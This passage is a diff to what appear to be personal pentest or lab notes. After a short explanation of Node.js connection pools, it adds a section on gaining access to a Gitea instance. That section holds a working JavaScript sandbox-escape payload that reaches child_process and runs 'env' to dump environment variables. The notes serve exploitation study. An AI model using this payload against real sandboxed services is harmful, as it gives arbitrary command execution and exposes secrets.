@@ -156,5 +156,23 @@ Its also using `pool`
 
 > A pool in Node.js is a **cache of reusable database connections** that are borrowed per request and returned afterward, avoiding the cost of opening a new connection each time
 
+# Access to the `gitea` instance
 
+```javascript
+const error = new Error();
+error.name = Symbol();
+const f = async () => error.stack;
+const promise = f();
+
+promise.catch(e => {
+    const Error = e.constructor;
+    const Function = Error.constructor;
+    const f = new Function(
+        "return process.mainModule.require('child_process').execSync('env').toString()"
+    );
+    console.log(f());
+});
+```
+
+Since i have already astablished the connectio
 
